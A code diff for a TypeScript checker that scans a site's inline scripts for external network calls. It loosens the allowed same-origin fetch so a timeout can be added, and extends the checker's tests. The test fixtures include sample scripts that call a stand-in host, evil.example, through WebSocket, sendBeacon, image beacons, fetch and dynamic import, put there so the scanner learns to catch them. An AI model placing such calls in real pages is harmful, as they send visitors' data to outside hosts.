@@ -879,8 +879,14 @@ async function inlineScriptProblems(html: string, page: string): Promise<string[
     if (NETWORK_API.test(text)) bad.push("inline script calls a network API besides fetch");
     const calls = text.match(/(?<![.\w])fetch\s*\(/g) || [];
     // The page's one script reads the site's own pages: a single fetch whose destination goes through the own-path check
-    // and which is made with mode same-origin.
-    if (calls.length !== 1 || !/fetch\(path, \{ headers: \{ Accept: accept \}, mode: 'same-origin', redirect: 'error' \}\)/.test(text)) bad.push("inline script has " + calls.length + " fetch calls or one that is not same-origin");
+    // and which is made with mode same-origin. Since 2026-12-14 the options sit in one variable, so a timeout signal can be
+    // added behind a feature check: the variable is declared once with exactly the old options, handed to the one fetch,
+    // and its only other use is the timeout signal (three mentions in all).
+    const fetchLocked = /var opts = \{ headers: \{ Accept: accept \}, mode: 'same-origin', redirect: 'error' \};/.test(text)
+      && /fetch\(path, opts\)/.test(text)
+      && /opts\.signal = AbortSignal\.timeout\(10000\);/.test(text)
+      && (text.match(/\bopts\b/g) || []).length === 3;
+    if (calls.length !== 1 || !fetchLocked) bad.push("inline script has " + calls.length + " fetch calls or one that is not same-origin");
   }
   return bad;
 }
@@ -904,6 +910,8 @@ test("the scan for external loads finds each kind of external reference it is me
     '<script>new WebSocket("wss://evil.example")</script>', '<script>navigator.sendBeacon("https://evil.example", "x")</script>', '<script>new Image().src = "https://evil.example/p.gif"</script>',
     "<script>var path = 1; fetch(path, { headers: { Accept: accept }, mode: 'same-origin', redirect: 'error' }); fetch('https://evil.example')</script>",
     "<script>fetch('https://evil.example')</script>", '<script>import("https://evil.example/m.js")</script>',
+    "<script>var opts = { headers: { Accept: accept }, mode: 'cors', redirect: 'error' }; opts.signal = AbortSignal.timeout(10000); fetch(path, opts)</script>",
+    "<script>var opts = { headers: { Accept: accept }, mode: 'same-origin', redirect: 'error' }; opts.mode = 'no-cors'; opts.signal = AbortSignal.timeout(10000); fetch(path, opts)</script>",
   ];
   for (const h of scripts) assert.ok((await inlineScriptProblems(h, page)).length > 0, h + " was not found");
   assert.deepEqual(await inlineScriptProblems('<script type="application/ld+json">{"@context":"https://schema.org"}</script>', page), []);
